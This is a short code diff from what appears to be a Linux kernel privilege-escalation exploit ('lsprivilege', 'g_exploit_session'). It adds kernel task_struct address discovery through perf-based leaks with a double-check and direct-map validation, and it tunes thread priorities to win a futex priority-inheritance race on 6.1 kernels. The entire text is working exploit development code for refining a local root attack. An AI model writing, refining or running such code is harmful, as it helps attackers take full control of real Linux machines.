@@ -21,6 +21,21 @@ namespace lsprivilege::race {
         support::disable_rseq_for_thread();
         int32_t tid = static_cast<int32_t>(syscall(SYS_gettid));
         race->waiter_tid.store(tid);
+        /* Resolve this thread's task_struct before the PI window. Two perf
+         * votes must agree and the result must sit in the direct map; otherwise
+         * publish 0 so the route fails closed instead of writing a static
+         * init_task alias as waiter->task. */
+        uintptr_t discovered_task = attack::perf_find_task();
+        uintptr_t confirmed_task = attack::perf_find_task();
+        if (discovered_task == 0 || confirmed_task != discovered_task ||
+            !attack::in_direct_map(discovered_task)) {
+            pr_warning("waiter task discovery refused first=%016zx second=%016zx\n",
+                       discovered_task, confirmed_task);
+            race->waiter_task.store(0);
+        } else {
+            race->waiter_task.store(discovered_task);
+            pr_info("waiter task discovered=%016zx\n", discovered_task);
+        }
         if (support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0) != 0)
             pr_error("waiter lock chain errno=%d\n", errno);
         race->waiter_ready.store(1);
@@ -127,11 +142,11 @@ namespace lsprivilege::race {
                     race->consumer_inflight.store(1);
                     errno = 0;
                     /* rotate the nice every call; (calls%19)+1 is what makes
-                 * sched_setattr succeed on 6.1 compact */
+                 * the PI walk succeed on 6.1 compact */
                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
                                             ? (calls_this_seq % 19) + 1
                                             : kernel::PSELECT_CONSUMER_NICE;
-                    long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
+                    long sched_ret = support::setpriority_tid(tid, consumer_nice);
                     if (sched_ret != 0) {
                         struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
                         long fret = support::futex_op(
